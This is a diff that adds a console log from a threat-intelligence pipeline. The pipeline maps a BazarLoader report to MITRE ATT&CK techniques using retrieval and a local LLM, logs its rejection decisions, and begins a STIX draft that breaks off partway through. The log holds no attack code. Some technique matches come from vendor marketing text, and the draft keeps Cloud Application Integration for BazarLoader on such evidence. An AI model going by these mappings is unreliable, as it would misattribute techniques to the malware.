@@ -1,0 +1,1154 @@
+
+============================================================================
+CTI PHASE-2 NORMALIZATION / VALIDATION / REPAIR PIPELINE
+============================================================================
+Reports           : 1
+Output            : H:\CTI-Phase2-v2\output_sample
+Schema            : H:\CTI-Phase2-v2\schemas\stix_lite_schema.json
+ATT&CK            : H:\CTI-Phase2-v2\enterprise-attack-18.1.json
+Profile           : final (rag=multigran, reranker=BAAI/bge-reranker-base)
+RAG top_k         : 3
+stix2 mode        : thesis-compatible allow_custom=True
+Repair            : deterministic only
+
+============================================================================
+PROCESSING: BazarLoader Adds Compromised Installers, ISO to Arrival and Delivery Vectors.txt
+============================================================================
+
+[1] Loading CTI report...
+[OK] Characters: 6694
+
+[2] Extracting entities...
+{
+  "domains": [],
+  "ips": [],
+  "urls": [],
+  "hashes": {
+    "md5": [],
+    "sha1": [],
+    "sha256": []
+  },
+  "registry_keys": [],
+  "file_names": [
+    "ste.exe",
+    "Rundll32.exe"
+  ],
+  "defanged_forms": {}
+}
+
+[3] Retrieving MITRE ATT&CK context (top_k=3)...
+[RAG] Loading embedding model...
+Loading weights:   0%|          | 0/103 [00:00<?, ?it/s]Loading weights: 100%|██████████| 103/103 [00:00<00:00, 2169.82it/s]
+[RERANK] Loading cross-encoder: BAAI/bge-reranker-base
+[RAG] Loading Chroma DB...
+[RAG] Loading original MITRE ATT&CK objects...
+[RAG] Ready.
+Loading weights:   0%|          | 0/201 [00:00<?, ?it/s]Loading weights:   2%|▏         | 5/201 [00:00<00:04, 42.75it/s]Loading weights:   5%|▍         | 10/201 [00:00<00:04, 41.12it/s]Loading weights:  13%|█▎        | 27/201 [00:00<00:01, 93.21it/s]Loading weights:  19%|█▉        | 38/201 [00:00<00:01, 98.66it/s]Loading weights: 100%|██████████| 201/201 [00:00<00:00, 444.41it/s]
+
+========== RAG CONTEXT ==========
+[RAG GROUNDING RULES]
+ATT&CK entries below are retrieval CANDIDATES; similarity is not evidence.
+Create an attack-pattern only if the ORIGINAL CTI REPORT itself shows the behaviour. Never create threat actors, malware, tools or campaigns from this context.
+via=direct: the report text matched the technique's own definition. via=relationship: it matched an ATT&CK procedure example that uses the technique (weaker, contextual). source_name is masked on purpose.
+
+[ATTACK PATTERNS]
+{"type":"attack-pattern","technique_id":"T1588.001","name":"Malware","via":"both","matched_chunk":11,"matched_field":"name","similarity":0.945,"evidence":"In addition, the deployment of BazarLoader malware for initial access is a known technique for modern ransomware such as Conti and Ryuk as service affiliates.","definition":"Adversaries may buy, steal, or download malware that can be used during targeting. Malicious software can include payloads, droppers, post-compromise tools, backdoors, packers, and C2 protocols."}
+{"type":"attack-pattern","technique_id":"T1587.001","name":"Malware","via":"both","matched_chunk":19,"matched_field":"name","similarity":0.931,"evidence":"Trend Micro™ Deep Discovery™ Email Inspector and InterScan™ Web Security perform custom sandboxing and advanced analysis techniques to prevent malware from ever...","definition":"Adversaries may develop malware and malware components that can be used during targeting."}
+{"type":"attack-pattern","technique_id":"T1072","name":"Software Deployment Tools","via":"direct","matched_chunk":18,"matched_field":"tactics","similarity":0.86,"evidence":"...engines, custom sandboxing, and seamless correlation across the entire attack life cycle such as tool ingress, exploits, C&C activities, and lateral movements.","definition":"Adversaries may gain access to and use centralized software suites installed within an enterprise to execute commands and move laterally through the network."}
+{"type":"attack-pattern","technique_id":"T1526","name":"Cloud Service Discovery","via":"direct","matched_chunk":20,"matched_field":"description","similarity":0.775,"evidence":"Cloud-specific security solutions such as Trend Micro™ Hybrid Cloud Security can help protect cloud-native systems and their various layers.","definition":"An adversary may attempt to enumerate the cloud services running on a system after gaining access."}
+{"type":"attack-pattern","technique_id":"T1586","name":"Compromise Accounts","via":"direct","matched_chunk":21,"matched_field":"name","similarity":0.596,"evidence":"Indicators of Compromise (IOCs): Visit this page to view the full list of IOCs.","definition":"Adversaries may compromise accounts with services that can be used during targeting. For operations incorporating social engineering, the utilization of an online persona may be important."}
+{"type":"attack-pattern","technique_id":"T1671","name":"Cloud Application Integration","via":"direct","matched_chunk":20,"matched_field":"name","similarity":0.574,"evidence":"Trend Micro Cloud One™ protects cloud-native systems by securing continuous-integration and continuous-delivery (CI/CD) pipelines and applications.","definition":"Adversaries may achieve persistence by leveraging OAuth application integrations in a software-as-a-service environment."}
+{"type":"attack-pattern","technique_id":"T1546.016","name":"Installer Packages","via":"direct","matched_chunk":4,"matched_field":"name","similarity":0.501,"evidence":"Arrival via compromised installers During one of our monitoring routines, we found compromised versions of VLC and TeamViewer packages bundled with BazarLoader.","definition":"Adversaries may establish persistence and elevate privileges by using an installer to trigger the execution of malicious content."}
+{"type":"attack-pattern","technique_id":"T1218.011","name":"Rundll32","via":"relationship","matched_chunk":8,"matched_field":"relationship.description","similarity":1.0,"evidence":"Rundll32.exe loads the malicious DLL and communicates with the C&C server, then proceeds to spawn a suspended MS Edge process to inject itself into it.","definition":"Adversaries may abuse rundll32.exe to proxy execution of malicious code."}
+{"type":"attack-pattern","technique_id":"T1059.007","name":"JavaScript","via":"relationship","matched_chunk":17,"matched_field":"relationship.description","similarity":0.999,"evidence":"Trend Micro Worry-Free™ Business Security can protect users and businesses from BazarLoader by detecting malicious files and spammed messages, JavaScript...","definition":"Adversaries may abuse various implementations of JavaScript for execution."}
+{"type":"attack-pattern","technique_id":"T1055.001","name":"Dynamic-link Library Injection","via":"relationship","matched_chunk":8,"matched_field":"relationship.description","similarity":0.997,"evidence":"Rundll32.exe loads the malicious DLL and communicates with the C&C server, then proceeds to spawn a suspended MS Edge process to inject itself into it.","definition":"Adversaries may inject dynamic-link libraries (DLLs) into processes in order to evade process-based defenses as well as possibly elevate privileges."}
+{"type":"attack-pattern","technique_id":"T1007","name":"System Service Discovery","via":"relationship","matched_chunk":14,"matched_field":"relationship.description","similarity":0.997,"evidence":"Download installers and updates only from their respective official websites and platforms.","definition":"Adversaries may try to gather information about registered local system services."}
+{"type":"attack-pattern","technique_id":"T1566.001","name":"Spearphishing Attachment","via":"relationship","matched_chunk":17,"matched_field":"relationship.description","similarity":0.996,"evidence":"Trend Micro Email Security delivers continuously updated protection to stop spam, malware, spear phishing, ransomware, and advanced targeted attacks before they...","definition":"Adversaries may send spearphishing emails with a malicious attachment in an attempt to gain access to victim systems. Spearphishing attachment is a specific variant of spearphishing."}
+{"type":"attack-pattern","technique_id":"T1566","name":"Phishing","via":"relationship","matched_chunk":17,"matched_field":"relationship.description","similarity":0.994,"evidence":"Trend Micro Email Security delivers continuously updated protection to stop spam, malware, spear phishing, ransomware, and advanced targeted attacks before they...","definition":"Adversaries may send phishing messages to gain access to victim systems. All forms of phishing are electronically delivered social engineering. Phishing can be targeted, known as spearphishing."}
+{"type":"attack-pattern","technique_id":"T1574.001","name":"DLL","via":"relationship","matched_chunk":7,"matched_field":"relationship.description","similarity":0.992,"evidence":"Arrival via ISO file: Meanwhile, we also found a delivery mechanism abusing ISO files, wherein DLL and LNK files contained inside execute the BazarLoader DLL in...","definition":"Adversaries may abuse dynamic-link library files (DLLs) in order to achieve persistence, escalate privileges, and evade defenses."}
+{"type":"attack-pattern","technique_id":"T1027.001","name":"Binary Padding","via":"relationship","matched_chunk":10,"matched_field":"relationship.description","similarity":0.99,"evidence":"...installers has been observed with other malware, the large file size can still challenge detection solutions — such as sandboxes — which may implement file size...","definition":"Adversaries may use binary padding to add junk data and change the on-disk representation of malware."}
+{"type":"attack-pattern","technique_id":"T1569.002","name":"Service Execution","via":"relationship","matched_chunk":14,"matched_field":"relationship.description","similarity":0.988,"evidence":"Download installers and updates only from their respective official websites and platforms.","definition":"Adversaries may abuse the Windows service control manager to execute malicious commands or payloads."}
+{"type":"attack-pattern","technique_id":"T1005","name":"Data from Local System","via":"relationship","matched_chunk":10,"matched_field":"relationship.description","similarity":0.982,"evidence":"For instance, while the use of compromised installers has been observed with other malware, the large file size can still challenge detection solutions — such...","definition":"Adversaries may search local system sources, such as file systems, configuration files, local databases, virtual machine files, or process memory, to find files of interest and sensitive data prior..."}
+{"type":"attack-pattern","technique_id":"T1030","name":"Data Transfer Size Limits","via":"relationship","matched_chunk":10,"matched_field":"relationship.description","similarity":0.978,"evidence":"...installers has been observed with other malware, the large file size can still challenge detection solutions — such as sandboxes — which may implement file size...","definition":"An adversary may exfiltrate data in fixed size chunks instead of whole files or limit packet sizes below certain thresholds."}
+{"type":"attack-pattern","technique_id":"T1566.002","name":"Spearphishing Link","via":"relationship","matched_chunk":19,"matched_field":"relationship.description","similarity":0.977,"evidence":"These effectively deter potential ransomware attacks that are delivered through malicious emails.","definition":"Adversaries may send spearphishing emails with a malicious link in an attempt to gain access to victim systems. Spearphishing with a link is a specific variant of spearphishing."}
+{"type":"attack-pattern","technique_id":"T1027.009","name":"Embedded Payloads","via":"relationship","matched_chunk":7,"matched_field":"relationship.description","similarity":0.967,"evidence":"Arrival via ISO file: Meanwhile, we also found a delivery mechanism abusing ISO files, wherein DLL and LNK files contained inside execute the BazarLoader DLL in...","definition":"Adversaries may embed payloads within other files to conceal malicious content from defenses."}
+{"type":"attack-pattern","technique_id":"T1090","name":"Proxy","via":"relationship","matched_chunk":13,"matched_field":"relationship.description","similarity":0.965,"evidence":"...solutions that allow for visibility in tracking processes of files, allowing security teams to detect malicious outgoing and incoming network communication and...","definition":"Adversaries may use a connection proxy to direct network traffic between systems or act as an intermediary for network communications to a command and control server to avoid direct connections to..."}
+{"type":"attack-pattern","technique_id":"T1497.001","name":"System Checks","via":"relationship","matched_chunk":16,"matched_field":"relationship.description","similarity":0.946,"evidence":"...to protect systems against malicious scripts, injection, ransomware, and memory and browser attacks related to fileless threats from initial access, execution,...","definition":"Adversaries may employ various system checks to detect and avoid virtualization and analysis environments."}
+{"type":"attack-pattern","technique_id":"T1218.005","name":"Mshta","via":"relationship","matched_chunk":16,"matched_field":"relationship.description","similarity":0.943,"evidence":"Trend Micro Apex One™ employs behavior analysis to protect systems against malicious scripts, injection, ransomware, and memory and browser attacks related to...","definition":"Adversaries may abuse mshta.exe to proxy execution of malicious .hta files and Javascript or VBScript through a trusted Windows utility."}
+{"type":"attack-pattern","technique_id":"T1055","name":"Process Injection","via":"relationship","matched_chunk":8,"matched_field":"relationship.description","similarity":0.936,"evidence":"Rundll32.exe loads the malicious DLL and communicates with the C&C server, then proceeds to spawn a suspended MS Edge process to inject itself into it.","definition":"Adversaries may inject code into processes in order to evade process-based defenses as well as possibly elevate privileges."}
+{"type":"attack-pattern","technique_id":"T1105","name":"Ingress Tool Transfer","via":"relationship","matched_chunk":11,"matched_field":"relationship.description","similarity":0.931,"evidence":"In addition, the deployment of BazarLoader malware for initial access is a known technique for modern ransomware such as Conti and Ryuk as service affiliates.","definition":"Adversaries may transfer tools or other files from an external system into a compromised environment."}
+{"type":"attack-pattern","technique_id":"T1057","name":"Process Discovery","via":"relationship","matched_chunk":6,"matched_field":"relationship.description","similarity":0.923,"evidence":"Using Trend Micro Vision One, we tracked the installer creating a process, “vlc-3.0.16-win3..2.tmp,” after executing ste.exe, which copies the latter executable...","definition":"Adversaries may attempt to get information about running processes on a system."}
+{"type":"attack-pattern","technique_id":"T1204.002","name":"Malicious File","via":"relationship","matched_chunk":7,"matched_field":"relationship.description","similarity":0.911,"evidence":"Arrival via ISO file: Meanwhile, we also found a delivery mechanism abusing ISO files, wherein DLL and LNK files contained inside execute the BazarLoader DLL in...","definition":"An adversary may rely upon a user opening a malicious file in order to gain execution. Users may be subjected to social engineering to get them to open a file that will lead to code execution."}
+{"type":"attack-pattern","technique_id":"T1574.005","name":"Executable Installer File Permissions Weakness","via":"relationship","matched_chunk":5,"matched_field":"relationship.description","similarity":0.905,"evidence":"As the installers load, it drops and executes a BazarLoader executable.","definition":"Adversaries may execute their own malicious payloads by hijacking the binaries used by an installer."}
+{"type":"attack-pattern","technique_id":"T1046","name":"Network Service Discovery","via":"relationship","matched_chunk":13,"matched_field":"relationship.description","similarity":0.869,"evidence":"...Enable security solutions that allow for visibility in tracking processes of files, allowing security teams to detect malicious outgoing and incoming network...","definition":"Adversaries may attempt to get a listing of services running on remote hosts and local network infrastructure devices, including those that may be vulnerable to remote software exploitation."}
+{"type":"attack-pattern","technique_id":"T1560","name":"Archive Collected Data","via":"relationship","matched_chunk":18,"matched_field":"relationship.description","similarity":0.813,"evidence":"It protects Microsoft Exchange, Microsoft Office 365, Google Apps, and other hosted and on-premises email solutions.","definition":"An adversary may compress and/or encrypt data that is collected prior to exfiltration."}
+{"type":"attack-pattern","technique_id":"T1588.002","name":"Tool","via":"relationship","matched_chunk":15,"matched_field":"relationship.description","similarity":0.808,"evidence":"...suspicious activity, even those that might seem insignificant when monitored from only a single layer, through multilayered protection and behavior detection.","definition":"Adversaries may buy, steal, or download software tools that can be used during targeting. Tools can be open or closed source, free or commercial."}
+{"type":"attack-pattern","technique_id":"T1027","name":"Obfuscated Files or Information","via":"relationship","matched_chunk":2,"matched_field":"relationship.description","similarity":0.805,"evidence":"One of the methods involves the use of compromised software installers as malicious actors bundle BazarLoader with legitimate programs.","definition":"Adversaries may attempt to make an executable or file difficult to discover or analyze by encrypting, encoding, or otherwise obfuscating its contents on the system or in transit."}
+
+[RELATIONSHIPS]
+[]
+
+[4] Generating INITIAL STIX draft...
+[EXTRACT] ATT&CK candidates=32 | batch_size=5 | batches=7
+[LLM] metadata extraction | prompt_chars=11069
+[OLLAMA] model=qwen2.5:7b | timeout=900s | num_ctx=24576 | num_predict=5000 | json_mode=True | stream=True
+[OLLAMA] Prompt size: 11069 characters (~2768 tokens estimated)
+[OLLAMA] streaming... elapsed=30s | received_chars=975
+[OLLAMA] streaming... elapsed=60s | received_chars=1935
+[OLLAMA] prompt_tokens=2318 | generated_tokens=497 | done_reason=stop
+[OLLAMA] total=87.5s (model load 0.0s) | prompt 24.1s @ 96 tok/s | generation 63.3s @ 7.9 tok/s
+[OLLAMA] stream_chunks=497 | stream_elapsed=63.28s
+[META] accepted: malware=1 actors=0 campaigns=0 iocs=0 links=0
+[LLM] ATT&CK batch 1/7 attempt 1/2 candidates=5 | prompt_chars=14155
+[OLLAMA] model=qwen2.5:7b | timeout=900s | num_ctx=24576 | num_predict=5000 | json_mode=True | stream=True
+[OLLAMA] Prompt size: 14155 characters (~3539 tokens estimated)
+[OLLAMA] streaming... elapsed=30s | received_chars=801
+[OLLAMA] prompt_tokens=2946 | generated_tokens=264 | done_reason=stop
+[OLLAMA] total=63.8s (model load 0.0s) | prompt 29.3s @ 101 tok/s | generation 34.4s @ 7.7 tok/s
+[OLLAMA] stream_chunks=264 | stream_elapsed=34.45s
+[ATT&CK] batch 1/7 attempt 1: accepted=5/5 | remaining=0
+[LLM] ATT&CK batch 2/7 attempt 1/2 candidates=5 | prompt_chars=14133
+[OLLAMA] model=qwen2.5:7b | timeout=900s | num_ctx=24576 | num_predict=5000 | json_mode=True | stream=True
+[OLLAMA] Prompt size: 14133 characters (~3534 tokens estimated)
+[OLLAMA] streaming... elapsed=30s | received_chars=918
+[OLLAMA] prompt_tokens=2940 | generated_tokens=420 | done_reason=stop
+[OLLAMA] total=77.4s (model load 0.0s) | prompt 21.6s @ 136 tok/s | generation 55.7s @ 7.5 tok/s
+[OLLAMA] stream_chunks=420 | stream_elapsed=55.75s
+[ATT&CK] batch 2/7 attempt 1: accepted=5/5 | remaining=0
+[LLM] ATT&CK batch 3/7 attempt 1/2 candidates=5 | prompt_chars=14282
+[OLLAMA] model=qwen2.5:7b | timeout=900s | num_ctx=24576 | num_predict=5000 | json_mode=True | stream=True
+[OLLAMA] Prompt size: 14282 characters (~3571 tokens estimated)
+[OLLAMA] streaming... elapsed=30s | received_chars=925
+[OLLAMA] prompt_tokens=2956 | generated_tokens=390 | done_reason=stop
+[OLLAMA] total=75.0s (model load 0.0s) | prompt 22.4s @ 132 tok/s | generation 52.5s @ 7.4 tok/s
+[OLLAMA] stream_chunks=390 | stream_elapsed=52.55s
+[ATT&CK] batch 3/7 attempt 1: accepted=5/5 | remaining=0
+[LLM] ATT&CK batch 4/7 attempt 1/2 candidates=5 | prompt_chars=14249
+[OLLAMA] model=qwen2.5:7b | timeout=900s | num_ctx=24576 | num_predict=5000 | json_mode=True | stream=True
+[OLLAMA] Prompt size: 14249 characters (~3563 tokens estimated)
+[OLLAMA] streaming... elapsed=30s | received_chars=782
+[OLLAMA] prompt_tokens=2948 | generated_tokens=295 | done_reason=stop
+[OLLAMA] total=61.5s (model load 0.0s) | prompt 22.3s @ 132 tok/s | generation 39.0s @ 7.6 tok/s
+[OLLAMA] stream_chunks=295 | stream_elapsed=39.01s
+[ATT&CK] batch 4/7 attempt 1: accepted=5/5 | remaining=0
+[LLM] ATT&CK batch 5/7 attempt 1/2 candidates=5 | prompt_chars=14296
+[OLLAMA] model=qwen2.5:7b | timeout=900s | num_ctx=24576 | num_predict=5000 | json_mode=True | stream=True
+[OLLAMA] Prompt size: 14296 characters (~3575 tokens estimated)
+[OLLAMA] streaming... elapsed=30s | received_chars=902
+[OLLAMA] prompt_tokens=2947 | generated_tokens=383 | done_reason=stop
+[OLLAMA] total=73.0s (model load 0.0s) | prompt 22.4s @ 132 tok/s | generation 50.6s @ 7.6 tok/s
+[OLLAMA] stream_chunks=383 | stream_elapsed=50.61s
+[ATT&CK] batch 5/7 attempt 1: accepted=5/5 | remaining=0
+[LLM] ATT&CK batch 6/7 attempt 1/2 candidates=5 | prompt_chars=14215
+[OLLAMA] model=qwen2.5:7b | timeout=900s | num_ctx=24576 | num_predict=5000 | json_mode=True | stream=True
+[OLLAMA] Prompt size: 14215 characters (~3554 tokens estimated)
+[OLLAMA] streaming... elapsed=30s | received_chars=875
+[OLLAMA] prompt_tokens=2945 | generated_tokens=356 | done_reason=stop
+[OLLAMA] total=69.5s (model load 0.0s) | prompt 22.4s @ 131 tok/s | generation 46.9s @ 7.6 tok/s
+[OLLAMA] stream_chunks=356 | stream_elapsed=46.97s
+[ATT&CK] batch 6/7 attempt 1: accepted=5/5 | remaining=0
+[LLM] ATT&CK batch 7/7 attempt 1/2 candidates=2 | prompt_chars=12792
+[OLLAMA] model=qwen2.5:7b | timeout=900s | num_ctx=24576 | num_predict=5000 | json_mode=True | stream=True
+[OLLAMA] Prompt size: 12792 characters (~3199 tokens estimated)
+[OLLAMA] prompt_tokens=2608 | generated_tokens=129 | done_reason=stop
+[OLLAMA] total=35.4s (model load 0.0s) | prompt 19.3s @ 135 tok/s | generation 16.0s @ 8.1 tok/s
+[OLLAMA] stream_chunks=129 | stream_elapsed=16.05s
+[ATT&CK] batch 7/7 attempt 1: accepted=2/2 | remaining=0
+[OK] extraction details saved: H:\CTI-Phase2-v2\debug\last_extraction.json
+[EXTRACT] ATT&CK evaluated=32/32 | model_supported=20 | accepted_supported=11
+[DRAFT] objects by type: attack-pattern=11, identity=1, malware=1, marking-definition=1, report=1
+[ADJUST] technique_decisions: technique kept; evidence shortened to a <=20-word contiguous verbatim span from the model-provided report evidence | {"technique_id": "T1671", "original_evidence_words": 25}
+[ADJUST] technique_decisions: technique kept; evidence shortened to a <=20-word contiguous verbatim span from the model-provided report evidence | {"technique_id": "T1546.016", "original_evidence_words": 22}
+[ADJUST] technique_decisions: technique kept; evidence shortened to a <=20-word contiguous verbatim span from the model-provided report evidence | {"technique_id": "T1218.011", "original_evidence_words": 25}
+[ADJUST] technique_decisions: technique kept; evidence shortened to a <=20-word contiguous verbatim span from the model-provided report evidence | {"technique_id": "T1566", "original_evidence_words": 21}
+[ADJUST] technique_decisions: technique kept; evidence shortened to a <=20-word contiguous verbatim span from the model-provided report evidence | {"technique_id": "T1055", "original_evidence_words": 25}
+[ADJUST] technique_decisions: technique kept; evidence shortened to a <=20-word contiguous verbatim span from the model-provided report evidence | {"technique_id": "T1057", "original_evidence_words": 21}
+[REJECT] links: link endpoint missing, unknown, or identical | {"source": "BazarLoader", "relationship": "drops", "target": "vlc-3.0.16-win3..2.tmp", "evidence": "During one of our monitoring routines, we found compromised versions of VLC and TeamViewer packages 
+[REJECT] links: link endpoint missing, unknown, or identical | {"source": "BazarLoader", "relationship": "drops", "target": "ste.exe", "evidence": "Trend Micro Vision One, we tracked the installer creating a process, “vlc-3.0.16-win3..2.tmp,” after executing ste.
+[REJECT] links: link endpoint missing, unknown, or identical | {"source": "BazarLoader", "relationship": "drops", "target": "msedge.exe", "evidence": "It then connects with the command and control (C&C) server and injects a copy of itself into a new suspended MS 
+[REJECT] links: link endpoint missing, unknown, or identical | {"source": "BazarLoader", "relationship": "drops", "target": "EnterDLL", "evidence": "Meanwhile, we also found a delivery mechanism abusing ISO files, wherein DLL and LNK files contained inside execut
+[REJECT] links: link endpoint missing, unknown, or identical | {"source": "BazarLoader", "relationship": "drops", "target": "msedge.exe", "evidence": "Rundll32.exe loads the malicious DLL and communicates with the C&C server, then proceeds to spawn a suspended MS
+[REJECT] technique_decisions: long/non-verbatim model evidence could not be canonicalized to a grounded <=20-word passage; candidate retrieval_evidence was absent, truncated, non-verbatim, or failed technique guards | {"technique_id": "T1588.001", "supported": true, "used_by": "", "evidence": "The deployment of BazarLoader malware for initial access is a known technique for modern ransomware such as Conti and Ryuk as service affiliate
+[REJECT] technique_decisions: long/non-verbatim model evidence could not be canonicalized to a grounded <=20-word passage; candidate retrieval_evidence was absent, truncated, non-verbatim, or failed technique guards | {"technique_id": "T1574.001", "supported": true, "used_by": "", "evidence": "Meanwhile, we also found a delivery mechanism abusing ISO files, wherein DLL and LNK files contained inside execute the BazarLoader DLL in it."
+[REJECT] technique_decisions: evidence does not contain the literal utility/interpreter required by T1569.002 (Service Execution) | {"technique_id": "T1569.002", "supported": true, "used_by": "", "evidence": "executes a BazarLoader executable"}
+[REJECT] technique_decisions: evidence is not a verbatim report passage and candidate retrieval_evidence was absent, truncated, non-verbatim, or failed technique guards | {"technique_id": "T1005", "supported": true, "used_by": "", "evidence": "searches local system sources"}
+[REJECT] technique_decisions: long/non-verbatim model evidence could not be canonicalized to a grounded <=20-word passage; candidate retrieval_evidence was absent, truncated, non-verbatim, or failed technique guards | {"technique_id": "T1090", "supported": true, "used_by": "", "evidence": "Trend Micro Apex One™ employs behavior analysis to protect systems against malicious scripts, injection, ransomware, and memory and browser attacks
+[REJECT] technique_decisions: long/non-verbatim model evidence could not be canonicalized to a grounded <=20-word passage; candidate retrieval_evidence was absent, truncated, non-verbatim, or failed technique guards | {"technique_id": "T1218.005", "supported": true, "used_by": "", "evidence": "Rundll32.exe loads the malicious DLL and communicates with the C&C server, then proceeds to spawn a suspended MS Edge process to inject itself 
+[REJECT] technique_decisions: T1105 requires an inbound file/tool transfer (download/fetch/retrieve/transfer/pull); a distribution site, URL mention, or generic deployment statement alone is insufficient | {"technique_id": "T1105", "supported": true, "used_by": "", "evidence": "During one of our monitoring routines, we found compromised versions of VLC and TeamViewer packages bundled with BazarLoader."}
+[REJECT] technique_decisions: long/non-verbatim model evidence could not be canonicalized to a grounded <=20-word passage; candidate retrieval_evidence was absent, truncated, non-verbatim, or failed technique guards | {"technique_id": "T1204.002", "supported": true, "used_by": "", "evidence": "Meanwhile, we also found a delivery mechanism abusing ISO files, wherein DLL and LNK files contained inside execute the BazarLoader DLL in..."}
+[REJECT] technique_decisions: evidence does not contain the literal utility/interpreter required by T1588.002 (Tool) | {"technique_id": "T1588.002", "supported": true, "used_by": "", "evidence": "One of the methods involves the use of compromised software installers as malicious actors bundle BazarLoader with legitimate programs."}
+
+========== INITIAL STIX DRAFT ==========
+{
+  "type": "bundle",
+  "id": "bundle--tmp-0",
+  "spec_version": "2.1",
+  "objects": [
+    {
+      "type": "report",
+      "id": "report--tmp-1",
+      "spec_version": "2.1",
+      "created": "2026-11-14T02:21:19Z",
+      "modified": "2026-11-14T02:21:19Z",
+      "name": "BazarLoader Campaigns and Delivery Mechanisms",
+      "published": "2026-11-14T02:21:19Z",
+      "report_types": [
+        "threat-report"
+      ],
+      "object_refs": []
+    },
+    {
+      "type": "malware",
+      "id": "malware--tmp-1",
+      "spec_version": "2.1",
+      "created": "2026-11-14T02:21:19Z",
+      "modified": "2026-11-14T02:21:19Z",
+      "name": "BazarLoader",
+      "is_family": true
+    },
+    {
+      "type": "attack-pattern",
+      "spec_version": "2.1",
+      "id": "attack-pattern--c31aebd6-c9b5-420f-ba2a-5853bbf897fa",
+      "created": "2025-03-20T22:21:59.326Z",
+      "created_by_ref": "identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5",
+      "revoked": false,
+      "external_references": [
+        {
+          "source_name": "mitre-attack",
+          "url": "https://attack.mitre.org/techniques/T1671",
+          "external_id": "T1671"
+        },
+        {
+          "source_name": "Wiz Midnight Blizzard 2024",
+          "description": "Lior Sonntag. (2024, February 8). Midnight Blizzard attack on Microsoft corporate environment: a detailed analysis, detections and recommendations. Retrieved March 20, 2025.",
+          "url": "https://www.wiz.io/blog/midnight-blizzard-microsoft-breach-analysis-and-best-practices"
+        },
+        {
+          "source_name": "Push Security SaaS Persistence 2022",
+          "description": "Luke Jennings. (2022, November 29). Maintaining persistent access in a SaaS-first world. Retrieved March 20, 2025.",
+          "url": "https://pushsecurity.com/blog/maintaining-persistent-access-in-a-saas-first-world/"
+        },
+        {
+          "source_name": "Push Security Slack Persistence 2023",
+          "description": "Luke Jennings. (2023, October 24). Slack Attack: A phisher's guide to persistence and lateral movement. Retrieved March 20, 2025.",
+          "url": "https://pushsecurity.com/blog/phishing-slack-persistence/"
+        },
+        {
+          "source_name": "Microsoft Malicious OAuth Applications 2022",
+          "description": "Microsoft Threat Intelligence. (2022, September 22). Malicious OAuth applications abuse cloud email services to spread spam. Retrieved March 20, 2025.",
+          "url": "https://www.microsoft.com/en-us/security/blog/2022/09/22/malicious-OAuth-applications-used-to-compromise-email-servers-and-spread-spam/"
+        },
+        {
+          "source_name": "Microsoft Entra ID Service Principals",
+          "description": "Microsoft. (2023, December 15). Application and service principal objects in Microsoft Entra ID. Retrieved February 28, 2024.",
+          "url": "https://learn.microsoft.com/en-us/entra/identity-platform/app-objects-and-service-principals?tabs=browser"
+        },
+        {
+          "source_name": "SaaS Attacks GitHub Evil Twin Integrations",
+          "description": "Push Security. (n.d.). Evil twin integrations. Retrieved March 20, 2025.",
+          "url": "https://github.com/pushsecurity/saas-attacks/blob/main/techniques/evil_twin_integrations/description.md"
+        },
+        {
+          "source_name": "Huntress Persistence Microsoft 365 Compromise 2024",
+          "description": "Sharon Martin. (2024, November 5). Legitimate Apps as Traitorware for Persistent Microsoft 365 Compromise. Retrieved March 20, 2025.",
+          "url": "https://www.huntress.com/blog/legitimate-apps-as-traitorware-for-persistent-microsoft-365-compromise"
+        },
+        {
+          "source_name": "Synes Cyber Corner Malicious Azure Application 2023",
+          "description": "syne0. (2023, July 10). Malicious Azure Application PERFECTDATA SOFTWARE and Microsoft 365 Business Email Compromise. Retrieved March 20, 2025.",
+          "url": "https://cybercorner.tech/malicious-azure-application-perfectdata-software-and-office365-business-email-compromise/"
+        }
+      ],
+      "object_marking_refs": [
+        "marking-definition--fa42a846-8d90-4e51-bc29-71d5b4802168"
+      ],
+      "modified": "2025-04-15T19:59:05.283Z",
+      "name": "Cloud Application Integration",
+      "description": "Adversaries may achieve persistence by leveraging OAuth application integrations in a software-as-a-service environment. Adversaries may create a custom application, add a legitimate application into the environment, or even co-opt an existing integration to achieve malicious ends.(Citation: Push Security SaaS Persistence 2022)(Citation: SaaS Attacks GitHub Evil Twin Integrations)\n\nOAuth is an open standard that allows users to authorize applications to access their information on their behalf. In a SaaS environment such as Microsoft 365 or Google Workspace, users may integrate applications to improve their workflow and achieve tasks.  \n\nLeveraging application integrations may allow adversaries to persist in an environment – for example, by granting consent to an application from a high-privileged adversary-controlled account in order to maintain access to its data, even in the event of losing access to the account.(Citation: Wiz Midnight Blizzard 2024)(Citation: Microsoft Malicious OAuth Applications 2022)(Citation: Huntress Persistence Microsoft 365 Compromise 2024) In some cases, integrations may remain valid even after the original consenting user account is disabled.(Citation: Push Security Slack Persistence 2023) Application integrations may also allow adversaries to bypass multi-factor authentication requirements through the use of [Application Access Token](https://attack.mitre.org/techniques/T1550/001)s. Finally, they may enable persistent [Automated Exfiltration](https://attack.mitre.org/techniques/T1020) over time.(Citation: Synes Cyber Corner Malicious Azure Application 2023)\n\nCreating or adding a new application may require the adversary to create a dedicated [Cloud Account](https://attack.mitre.org/techniques/T1136/003) for the application and assign it [Additional Cloud Roles](https://attack.mitre.org/techniques/T1098/003) – for example, in Microsoft 365 environments, an application can only access resources via an associated service principal.(Citation: Microsoft Entra ID Service Principals)  ",
+      "kill_chain_phases": [
+        {
+          "kill_chain_name": "mitre-attack",
+          "phase_name": "persistence"
+        }
+      ],
+      "x_mitre_attack_spec_version": "3.2.0",
+      "x_mitre_deprecated": false,
+      "x_mitre_detection": "",
+      "x_mitre_domains": [
+        "enterprise-attack"
+      ],
+      "x_mitre_is_subtechnique": false,
+      "x_mitre_modified_by_ref": "identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5",
+      "x_mitre_platforms": [
+        "Office Suite",
+        "SaaS"
+      ],
+      "x_mitre_version": "1.0"
+    },
+    {
+      "type": "attack-pattern",
+      "spec_version": "2.1",
+      "id": "attack-pattern--da051493-ae9c-4b1b-9760-c009c46c9b56",
+      "created": "2022-09-27T18:02:16.026Z",
+      "created_by_ref": "identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5",
+      "revoked": false,
+      "external_references": [
+        {
+          "source_name": "mitre-attack",
+          "url": "https://attack.mitre.org/techniques/T1546/016",
+          "external_id": "T1546.016"
+        },
+        {
+          "source_name": "Application Bundle Manipulation Brandon Dalton",
+          "description": "Brandon Dalton. (2022, August 9). A bundle of nerves: Tweaking macOS security controls to thwart application bundle manipulation. Retrieved September 27, 2022.",
+          "url": "https://redcanary.com/blog/mac-application-bundles/"
